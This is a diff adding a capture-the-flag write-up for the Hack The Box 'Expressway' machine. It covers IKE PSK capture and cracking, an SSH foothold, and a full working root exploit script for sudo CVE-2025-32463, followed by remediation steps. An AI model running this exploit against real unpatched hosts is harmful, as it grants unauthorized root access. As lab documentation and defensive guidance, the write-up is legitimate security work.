@@ -1,0 +1,143 @@
+# Expressway — HTB (Easy)
+
+**Author:** Jayant Sharma
+
+**Target:** Expressway
+
+**Date:** 2025-09-26
+
+**Summary:**
+This repository contains a concise walkthrough for the HTB *Expressway* (easy) machine: initial reconnaissance, IKE/IPsec PSK recovery, SSH foothold as `ike`, and a local privilege escalation to root via a `sudo` vulnerability (CVE‑2025‑32463).
+
+> **Legal / Ethics:** This repository is for documenting an **authorized** penetration test of an HTB lab machine. Do **not** run the included exploit code on any system you do not own or have explicit permission to test.
+
+---
+
+## Repository layout
+
+```
+README.md                <- this file
+poC/
+  └── exploit.sh         <- local PoC used to escalate to root (place in poC/)
+artifacts/
+  └── expressway_artifacts.tar.gz (optional)
+```
+
+---
+
+## Quick summary of the attack path
+
+1. TCP & UDP enumeration — found SSH, TFTP, and IKE (IPsec) services.
+2. `ike-scan` (Aggressive Mode) → captured PSK parameters.
+3. Offline cracking with `psk-crack` → recovered PSK: `freakingrockstarontheroad`.
+4. SSH as user `ike` → captured `user.txt`.
+5. Local enumeration → discovered `sudo` v1.9.17 (vulnerable to CVE‑2025‑32463).
+6. Ran local PoC (see `poC/exploit.sh`) → spawned root shell and captured `root.txt`.
+
+---
+
+## How to reproduce (short)
+
+1. Recon (from attacker VM):
+
+```bash
+nmap -sV -sC -Pn 10.129.238.52
+sudo nmap -sU --top-ports 200 -sV -sC -T4 10.129.238.52
+```
+
+2. IKE / PSK capture & crack:
+
+```bash
+sudo ike-scan -A 10.129.238.52
+sudo ike-scan -M -A --id=ike@expressway.htb 10.129.238.52
+# copy the colon-separated IKE PSK parameters line into ike_psk_params.txt
+psk-crack -d /usr/share/wordlists/rockyou.txt ike_psk_params.txt
+# got: freakingrockstarontheroad
+```
+
+3. SSH foothold:
+
+```bash
+ssh ike@10.129.238.52
+cat user.txt
+```
+
+4. Local check for vulnerable sudo:
+
+```bash
+sudo -V
+sudo -R woot woot    # quick indicator test ("No such file or directory" suggests vulnerability)
+```
+
+5. Run local PoC to get root (on the target as `ike`):
+
+```bash
+# create poC/exploit.sh with the provided content, chmod +x and run
+cd /home/ike
+mkdir -p poC && cd poC
+# paste exploit.sh contents (see below) and run
+chmod +x exploit.sh
+./exploit.sh
+# you should see a root shell prompt
+cat /root/root.txt
+```
+
+---
+
+## poC/exploit.sh (place this file under `poC/`)
+
+> **WARNING:** This is a proof-of-concept exploit. Use only on authorized systems (HTB lab). Copy the following into `poC/exploit.sh`.
+
+```bash
+#!/bin/bash
+# exploit.sh
+# CVE-2025-32463 – sudo -R (chwoot) PoC
+# Creates a temporary NSS shared object with a constructor that sets UID/GID to 0
+
+STAGE=$(mktemp -d /tmp/sudowoot.stage.XXXXXX)
+cd ${STAGE?} || exit 1
+
+cat > woot1337.c<<'EOF'
+#include <stdlib.h>
+#include <unistd.h>
+
+__attribute__((constructor)) void woot(void) {
+  setreuid(0,0);
+  setregid(0,0);
+  chdir("/");
+  execl("/bin/bash", "/bin/bash", NULL);
+}
+EOF
+
+mkdir -p woot/etc libnss_
+echo "passwd: /woot1337" > woot/etc/nsswitch.conf
+cp /etc/group woot/etc
+
+gcc -shared -fPIC -Wl,-init,woot -o libnss_/woot1337.so.2 woot1337.c
+
+echo "woot!"
+sudo -R woot woot
+rm -rf ${STAGE?}
+
+---
+
+## Remediation & mitigation
+
+1. **Patch `sudo`** to a fixed release (>= `1.9.17p1`) that addresses CVE‑2025‑32463.
+2. Avoid allowing untrusted users to compile and run code on production hosts.
+3. Monitor for local compilation and suspicious temporary libraries and odd `sudo -R` usage.
+4. Audit sudoers for excessive privileges and follow least-privilege principles.
+
+---
+
+## References
+
+* CVE‑2025‑32463 — sudo chwoot (https://github.com/kh4sh3i/CVE-2025-32463)
+* `ike-scan` / `psk-crack` documentation (https://github.com/royhills/ike-scan)
+* HTB lab: Expressway (for educational use only)
+
+---
+
+## License
+
+This repository is provided for educational purposes. Use only on systems you are authorized to test.
